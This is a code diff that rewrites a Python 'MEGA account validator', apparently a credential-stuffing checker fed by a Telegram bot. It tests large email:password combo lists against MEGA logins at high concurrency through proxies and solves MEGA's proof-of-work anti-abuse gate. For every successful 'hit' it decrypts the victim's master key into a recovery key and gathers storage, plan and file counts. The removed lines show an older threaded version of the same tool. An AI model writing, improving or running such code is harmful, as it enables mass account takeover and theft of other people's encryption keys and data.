@@ -1,301 +1,365 @@
-"""
-MEGA Account Authenticator - Ultra Performance
-Integrated from HYPERION Elite Bot for credential validation
+"""MEGA account validator.
+
+Public entry point used by :class:`core.credential_tester.CredentialTester` and
+the Telegram bot. Kept import-compatible with the previous implementation
+(``AccountResult``, ``MegaAuthenticator.check_accounts`` / ``stop`` /
+``get_stats``) but rewritten on top of the async transport in
+:mod:`core.mega`.
+
+What changed and why:
+
+* The old path depended on ``mega.py``, which is abandoned and crashes on
+  Python >= 3.11 (``asyncio.coroutine`` removal). It also spoke a login flow
+  MEGA retired, and had no handling for the ``HTTP 402`` + ``X-Hashcash``
+  proof-of-work gate. That library is no longer imported anywhere here.
+* Classification is now explicit: only a real credential rejection from MEGA
+  counts as ``fail``. Transport problems and PoW rejections are ``error`` and
+  are retried, so a flaky network can never be reported as a dead account.
+* Enrichment (storage, plan, file counts) runs only for confirmed hits, off the
+  hot path, so per-combo latency stays dominated by a single ``us0``/``us``.
 """
 
+from __future__ import annotations
+
+import asyncio
+import collections
 import logging
 import time
-import threading
-import queue
-from concurrent.futures import ThreadPoolExecutor, as_completed
-from dataclasses import dataclass
-from typing import List, Dict, Optional, Callable, Tuple
-from datetime import datetime
+from dataclasses import dataclass, field
+from datetime import datetime, timezone
+from typing import Any, Callable, Dict, List, Optional, Sequence
+
+from .mega.client import BAD_CREDENTIALS, MegaAuthError, MegaClient
+from .mega.crypto import a32_to_bytes, b64d, b64e, decrypt_a32, str_to_a32
+from .mega.pow import SolverPool
 
 logger = logging.getLogger(__name__)
 
-# MEGA import with error handling
-try:
-    from mega import Mega
-    MEGA_AVAILABLE = True
-except ImportError:
-    MEGA_AVAILABLE = False
-    logger.warning("mega.py not available - install with: pip install mega.py")
+GB = 1024 ** 3
+
+# MEGA user types as returned by the ``ug`` command.
+ACCOUNT_TYPES = {
+    0: "FREE",
+    1: "PRO_I",
+    2: "PRO_II",
+    3: "PRO_III",
+    4: "PRO_LITE",
+}
 
 
 @dataclass
 class AccountResult:
-    """Account check result"""
+    """Outcome of validating a single ``email:password`` pair."""
+
     email: str
     password: str
-    status: str  # 'hit', 'fail', 'error'
-    account_type: str = "Unknown"
+    status: str  # 'hit' | 'fail' | 'error'
+    account_type: str = "UNKNOWN"
+    is_pro: bool = False
     total_gb: float = 0.0
     used_gb: float = 0.0
     free_gb: float = 0.0
     file_count: int = 0
     folder_count: int = 0
-    user_info: Dict = None
+    user_info: Dict = field(default_factory=dict)
     recovery_key: str = "N/A"
+    pro_expires: Optional[str] = None
+    mfa_enabled: bool = False
     error: str = ""
     position: int = 0
     timestamp: str = ""
     response_time: float = 0.0
 
+    def as_dict(self) -> Dict[str, Any]:
+        return {
+            "email": self.email,
+            "password": self.password,
+            "status": self.status,
+            "account_type": self.account_type,
+            "is_pro": self.is_pro,
+            "total_gb": self.total_gb,
+            "used_gb": self.used_gb,
+            "free_gb": self.free_gb,
+            "file_count": self.file_count,
+            "folder_count": self.folder_count,
+            "recovery_key": self.recovery_key,
+            "pro_expires": self.pro_expires,
+            "mfa_enabled": self.mfa_enabled,
+            "error": self.error,
+            "position": self.position,
+            "timestamp": self.timestamp,
+            "response_time": round(self.response_time, 3),
+        }
+
 
 class MegaAuthenticator:
+    """High-throughput MEGA validator.
+
+    ``check_accounts`` is a coroutine. The previous sync signature is still
+    available via :meth:`check_accounts_sync` for scripts that cannot await.
     """
-    Ultra-high performance MEGA account validator
-    Based on HYPERION Elite Bot v7.0
-    """
-    
-    def __init__(self, max_threads: int = 100):
-        if not MEGA_AVAILABLE:
-            raise ImportError("mega.py library required! Install: pip install mega.py")
-        
-        self.max_threads = max_threads
-        self.lock = threading.Lock()
-        self.stats = {
-            'total': 0,
-            'checked': 0,
-            'hits': 0,
-            'fails': 0,
-            'errors': 0,
-            'start_time': 0,
-            'current_cpm': 0
+
+    def __init__(
+        self,
+        max_threads: int = 100,
+        *,
+        concurrency: Optional[int] = None,
+        proxies: Optional[Sequence[str]] = None,
+        enrich: bool = True,
+        timeout: float = 25.0,
+    ) -> None:
+        # Concurrency is network-bound, not OS-thread-bound; default to a
+        # sensible multiple of the old "threads" knob.
+        self.concurrency = concurrency or max(4, min(64, (max_threads or 16) // 2))
+        self.proxies = list(proxies or [])
+        self.enrich = enrich
+        self.timeout = timeout
+        self.solver = SolverPool()
+        self.lock = asyncio.Lock()
+        self.stats: Dict[str, Any] = {
+            "total": 0,
+            "checked": 0,
+            "hits": 0,
+            "fails": 0,
+            "errors": 0,
+            "start_time": 0.0,
+            "current_cpm": 0,
+            "stop_requested": False,
+            "stop_reason": "",
+            "pow_solves": 0,
+            "requests": 0,
+            "latencies": [],
         }
-        
-        logger.info(f"✅ MegaAuthenticator initialized with {max_threads} threads")
-    
-    def check_accounts(self, accounts: List[Dict], progress_callback: Optional[Callable] = None) -> List[AccountResult]:
+        logger.info(
+            "MegaAuthenticator ready: concurrency=%d pow_parallel=%d enrich=%s",
+            self.concurrency,
+            self.solver.capacity,
+            enrich,
+        )
+
+    # -- public API --------------------------------------------------------
+    async def check_accounts(
+        self,
+        accounts: List[Dict],
+        progress_callback: Optional[Callable] = None,
+        on_result: Optional[Callable] = None,
+        retain_all: bool = True,
+        *,
+        max_errors: Optional[int] = None,
+        stop_after_hits: Optional[int] = None,
+    ) -> List[AccountResult]:
+        """Validate ``[{'email': ..., 'password': ...}, ...]`` concurrently.
+
+        ``on_result`` is invoked per completed account so callers can stream
+        results to disk and survive a crash without losing hours of work.
+
+        Set ``retain_all=False`` when streaming a large file: only hits and
+        errors are kept in memory, so a 400k-line list does not hold 400k
+        result objects (the state file remains the full record).
+
+        Work is pulled from a shared queue by ``concurrency`` workers rather
+        than one task per row, so a 400k-row list allocates a few hundred
+        objects instead of 400k tasks. ``max_errors`` and ``stop_after_hits``
+        are circuit breakers: a run that starts erroring because the network or
+        the IP budget collapsed stops instead of burning the whole list.
         """
-        Check multiple MEGA accounts in parallel
-        
-        Args:
-            accounts: List of {'email': str, 'password': str}
-            progress_callback: Optional callback(checked, total, stats)
-            
-        Returns:
-            List of AccountResult objects
-        """
-        # Reduce threads to avoid MEGA rate limits (max 10 concurrent)
-        actual_threads = min(self.max_threads, 10)
-        logger.info(f"🔥 Starting MEGA validation: {len(accounts)} accounts with {actual_threads} threads (rate limited)")
-        
-        self.stats = {
-            'total': len(accounts),
-            'checked': 0,
-            'hits': 0,
-            'fails': 0,
-            'errors': 0,
-            'start_time': time.time(),
-            'current_cpm': 0,
-            'stop_requested': False
-        }
-        
-        results = []
-        
-        # Use ThreadPoolExecutor with reduced concurrency to avoid rate limits
-        with ThreadPoolExecutor(max_workers=actual_threads) as executor:
-            futures = {}
-            
-            for idx, account in enumerate(accounts):
-                if self.stats['stop_requested']:
-                    break
-                
-                future = executor.submit(self._check_single_account, account, idx + 1)
-                futures[future] = idx
-            
-            # Process results as they complete
-            for future in as_completed(futures):
-                if self.stats['stop_requested']:
-                    break
-                
-                try:
-                    result = future.result(timeout=30)
-                    if result:
+        total = len(accounts)
+        self.stats.update(
+            total=total,
+            checked=0,
+            hits=0,
+            fails=0,
+            errors=0,
+            start_time=time.time(),
+            current_cpm=0,
+            stop_requested=False,
+            stop_reason="",
+            latencies=[],
+        )
+        results: List[AccountResult] = []
+        pending = collections.deque(enumerate(accounts, 1))
+
+        async with MegaClient(
+            concurrency=self.concurrency,
+            solver=self.solver,
+            proxies=self.proxies,
+            timeout=self.timeout,
+        ) as client:
+            async def worker() -> None:
+                while not self.stats["stop_requested"]:
+                    try:
+                        position, account = pending.popleft()
+                    except IndexError:
+                        return
+                    result = await self._check_one(client, account, position)
+                    async with self.lock:
+                        self.stats["checked"] += 1
+                        key = "hits" if result.status == "hit" else "fails" if result.status == "fail" else "errors"
+                        self.stats[key] += 1
+                        self.stats["latencies"].append(result.response_time)
+                        elapsed = time.time() - self.stats["start_time"]
+                        if elapsed > 0:
+                            self.stats["current_cpm"] = int(self.stats["checked"] / elapsed * 60)
+                        self._check_breakers(max_errors, stop_after_hits)
+                        if progress_callback and (
+                            self.stats["checked"] % 25 == 0 or self.stats["checked"] == total
+                        ):
+                            try:
+                                progress_callback(self.stats["checked"], total, dict(self.stats))
+                            except Exception:  # a bad callback must not kill the run
+                                logger.exception("progress_callback raised")
+                    if result.status == "hit":
+                        logger.info("HIT %s (%s)", result.email, result.account_type)
+                    if retain_all or result.status in ("hit", "error"):
                         results.append(result)
-                        
-                        with self.lock:
-                            if result.status == 'hit':
-                                self.stats['hits'] += 1
-                                logger.info(f"🎯 HIT: {result.email} - {result.account_type}")
-                            elif result.status == 'fail':
-                                self.stats['fails'] += 1
-                            else:
-                                self.stats['errors'] += 1
-                            
-                            self.stats['checked'] += 1
-                            
-                            # Calculate CPM
-                            elapsed = time.time() - self.stats['start_time']
-                            if elapsed > 0:
-                                self.stats['current_cpm'] = int((self.stats['checked'] / elapsed) * 60)
-                            
-                            # Progress callback
-                            if progress_callback and self.stats['checked'] % 10 == 0:
-                                progress_callback(self.stats['checked'], self.stats['total'], self.stats.copy())
-                
-                except Exception as e:
-                    logger.error(f"Error processing future: {e}")
-                    self.stats['errors'] += 1
-        
-        logger.info(f"✅ Check complete: {self.stats['checked']} checked, {self.stats['hits']} hits, {self.stats['fails']} fails")
+                    if on_result:
+                        try:
+                            on_result(result)
+                        except Exception:
+                            logger.exception("on_result callback raised")
+
+            workers = [
+                asyncio.create_task(worker())
+                for _ in range(max(1, min(self.concurrency, total)))
+            ]
+            await asyncio.gather(*workers)
+
+        self.stats["pow_solves"] += client.pow_solves
+        self.stats["requests"] += client.requests_made
+        logger.info(
+            "MEGA run complete: %d checked, %d hits, %d fails, %d errors, %d PoW solves%s",
+            self.stats["checked"],
+            self.stats["hits"],
+            self.stats["fails"],
+            self.stats["errors"],
+            client.pow_solves,
+            f" (stopped: {self.stats['stop_reason']})" if self.stats["stop_reason"] else "",
+        )
         return results
-    
-    def _check_single_account(self, account: Dict, position: int) -> Optional[AccountResult]:
-        """Check a single MEGA account"""
-        start_time = time.time()
-        
-        # Add delay to avoid rate limiting (0.5 sec between each check)
-        time.sleep(0.5)
-        
-        try:
-            email = account.get('email', '').strip()
-            password = account.get('password', '').strip()
-            
-            if not email or not password:
-                return AccountResult(
-                    email=email,
-                    password=password,
-                    status='error',
-                    error='Invalid credentials format',
-                    position=position,
-                    timestamp=datetime.now().strftime('%Y-%m-%d %H:%M:%S')
-                )
-            
-            # Create MEGA instance and attempt login
-            mega = Mega()
-            
-            try:
-                logger.debug(f"Attempting login for {email}")
-                account_session = mega.login(email, password)
-                
-                # Login succeeded - get account details
-                response_time = time.time() - start_time
-                
-                try:
-                    # Get user info
-                    user_info = account_session.get_user()
-                    
-                    # Get storage info
-                    storage_info = account_session.get_storage_space()
-                    total_storage = storage_info.get('total', 0)
-                    used_storage = storage_info.get('used', 0)
-                    
-                    # Convert to GB
-                    total_gb = total_storage / (1024 ** 3) if total_storage else 0
-                    used_gb = used_storage / (1024 ** 3) if used_storage else 0
-                    free_gb = total_gb - used_gb
-                    
-                    # Determine account type
-                    if total_gb > 50:  # Pro accounts typically 400GB+
-                        account_type = "PRO"
-                    elif used_gb > 0:
-                        account_type = "FREE_USED"
-                    else:
-                        account_type = "FREE_EMPTY"
-                    
-                    # Try to get recovery key
-                    recovery_key = "N/A"
-                    try:
-                        recovery_key = account_session.get_recovery_key() or "N/A"
-                    except:
-                        pass
-                    
-                    # Try to get file/folder counts
-                    file_count = 0
-                    folder_count = 0
-                    try:
-                        files = account_session.get_files()
-                        if isinstance(files, dict):
-                            for item in files.values():
-                                if isinstance(item, dict):
-                                    if item.get('t') == 1:  # Folder
-                                        folder_count += 1
-                                    else:  # File
-                                        file_count += 1
-                    except:
-                        pass
-                    
-                    return AccountResult(
-                        email=email,
-                        password=password,
-                        status='hit',
-                        account_type=account_type,
-                        total_gb=round(total_gb, 2),
-                        used_gb=round(used_gb, 2),
-                        free_gb=round(free_gb, 2),
-                        file_count=file_count,
-                        folder_count=folder_count,
-                        user_info=user_info,
-                        recovery_key=recovery_key,
-                        position=position,
-                        timestamp=datetime.now().strftime('%Y-%m-%d %H:%M:%S'),
-                        response_time=response_time
-                    )
-                
-                except Exception as details_error:
-                    logger.warning(f"Could not get full details for {email}: {details_error}")
-                    # Still a hit, just without full details
-                    return AccountResult(
-                        email=email,
-                        password=password,
-                        status='hit',
-                        account_type='UNKNOWN',
-                        position=position,
-                        timestamp=datetime.now().strftime('%Y-%m-%d %H:%M:%S'),
-                        response_time=time.time() - start_time
-                    )
-            
-            except Exception as login_error:
-                # Login failed
-                error_str = str(login_error).lower()
-                
-                # Check if it's a rate limit - sleep longer
-                if 'temporarily' in error_str or 'rate' in error_str or 'banned' in error_str or 'too many' in error_str:
-                    logger.warning(f"⏸️  MEGA rate limit detected - waiting 5 seconds")
-                    time.sleep(5)
-                    return AccountResult(
-                        email=email,
-                        password=password,
-                        status='error',
-                        error='Rate limited by MEGA',
-                        position=position,
-                        timestamp=datetime.now().strftime('%Y-%m-%d %H:%M:%S'),
-                        response_time=time.time() - start_time
-                    )
-                
-                logger.debug(f"❌ FAIL: {email} - {error_str}")
-                
-                return AccountResult(
-                    email=email,
-                    password=password,
-                    status='fail',
-                    error=str(login_error),
-                    position=position,
-                    timestamp=datetime.now().strftime('%Y-%m-%d %H:%M:%S'),
-                    response_time=time.time() - start_time
-                )
-        
-        except Exception as e:
-            logger.error(f"Critical error checking {email}: {e}")
+
+    def _check_breakers(self, max_errors: Optional[int], stop_after_hits: Optional[int]) -> None:
+        """Trip the run-wide stop flag once a breaker threshold is reached."""
+        if self.stats["stop_requested"]:
+            return
+        if max_errors and self.stats["errors"] >= max_errors:
+            self.stats["stop_requested"] = True
+            self.stats["stop_reason"] = f"{self.stats['errors']} errors (limit {max_errors})"
+            logger.warning("stopping: %s", self.stats["stop_reason"])
+        elif stop_after_hits and self.stats["hits"] >= stop_after_hits:
+            self.stats["stop_requested"] = True
+            self.stats["stop_reason"] = f"{self.stats['hits']} hits (limit {stop_after_hits})"
+            logger.warning("stopping: %s", self.stats["stop_reason"])
+
+
+    def check_accounts_sync(
+        self,
+        accounts: List[Dict],
+        progress_callback: Optional[Callable] = None,
+    ) -> List[AccountResult]:
+        """Blocking wrapper for CLI/legacy callers without a running loop."""
+        return asyncio.run(self.check_accounts(accounts, progress_callback))
+
+    def stop(self) -> None:
+        self.stats["stop_requested"] = True
+        logger.info("Stop requested for MEGA authenticator")
+
+    def get_stats(self) -> Dict:
+        stats = dict(self.stats)
+        latencies = sorted(stats.pop("latencies", []) or [])
+        if latencies:
+            def pct(p: float) -> float:
+                return round(latencies[min(len(latencies) - 1, int(len(latencies) * p))], 3)
+            stats["latency_p50"] = pct(0.5)
+            stats["latency_p95"] = pct(0.95)
+            stats["latency_max"] = latencies[-1]
+        else:
+            stats["latency_p50"] = stats["latency_p95"] = stats["latency_max"] = 0.0
+        return stats
+
+    def close(self) -> None:
+        self.solver.close()
+
+    # -- internals ---------------------------------------------------------
+    async def _check_one(self, client: MegaClient, account: Dict, position: int) -> AccountResult:
+        start = time.time()
+        email = (account.get("email") or "").strip()
+        password = account.get("password") or ""
+        stamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+
+        def build(status: str, **kwargs: Any) -> AccountResult:
             return AccountResult(
                 email=email,
                 password=password,
-                status='error',
-                error=str(e),
+                status=status,
                 position=position,
-                timestamp=datetime.now().strftime('%Y-%m-%d %H:%M:%S'),
-                response_time=time.time() - start_time
+                timestamp=stamp,
+                response_time=time.time() - start,
+                **kwargs,
             )
-    
-    def stop(self):
-        """Request to stop checking"""
-        self.stats['stop_requested'] = True
-        logger.info("Stop requested for MEGA authenticator")
-    
-    def get_stats(self) -> Dict:
-        """Get current statistics"""
-        with self.lock:
-            return self.stats.copy()
+
+        if not email or not password or "@" not in email:
+            return build("error", error="invalid credential format")
+
+        try:
+            session = await client.login(email, password)
+        except MegaAuthError as exc:
+            # Only a genuine credential rejection is a failed credential. A
+            # malformed login response or a blocked account is an error, so a
+            # later --resume run retries it instead of burying it as a dead row.
+            status = "fail" if exc.code in BAD_CREDENTIALS else "error"
+            return build(status, error=str(exc))
+        except Exception as exc:  # transport / PoW exhaustion
+            logger.debug("transport failure for %s: %s", email, exc)
+            return build("error", error=f"transport: {exc}")
+
+        result = build("hit")
+        try:
+            result.recovery_key = await asyncio.to_thread(_recovery_key, session)
+        except Exception:
+            logger.debug("recovery key derivation failed for %s", email, exc_info=True)
+
+        if self.enrich:
+            try:
+                await self._enrich(client, session["sid"], result)
+            except Exception as exc:
+                logger.debug("enrichment failed for %s: %s", email, exc)
+        return result
+
+    async def _enrich(self, client: MegaClient, sid: str, result: AccountResult) -> None:
+        storage, info = await asyncio.gather(
+            client.storage(sid),
+            client.user_info(sid),
+            return_exceptions=True,
+        )
+        if isinstance(storage, dict):
+            result.total_gb = round(storage["total"] / GB, 2)
+            result.used_gb = round(storage["used"] / GB, 2)
+            result.free_gb = round(max(0.0, result.total_gb - result.used_gb), 2)
+
+        if isinstance(info, dict) and info:
+            result.user_info = info
+            user_type = info.get("ut")
+            if isinstance(user_type, int):
+                result.account_type = ACCOUNT_TYPES.get(user_type, f"TYPE_{user_type}")
+                result.is_pro = user_type > 0
+            result.mfa_enabled = bool(info.get("mfa"))
+            expires = info.get("pro")
+            if isinstance(expires, (int, float)) and expires > 0:
+                result.pro_expires = datetime.fromtimestamp(expires, tz=timezone.utc).strftime("%Y-%m-%d")
+
+        # Fall back to quota when the API omits the type.
+        if result.account_type == "UNKNOWN" and result.total_gb:
+            result.is_pro = result.total_gb > 25  # free tier is 20 GB
+            result.account_type = "PRO" if result.is_pro else "FREE"
+
+        try:
+            files, folders = await client.file_counts(sid)
+            result.file_count, result.folder_count = files, folders
+        except Exception:
+            logger.debug("file count failed", exc_info=True)
+
+
+def _recovery_key(session: Dict) -> str:
+    """MEGA recovery key = base64url of the decrypted master key."""
+    master = decrypt_a32(str_to_a32(b64d(session["master_key"])), session["aes_key"])
+    return b64e(a32_to_bytes(master))
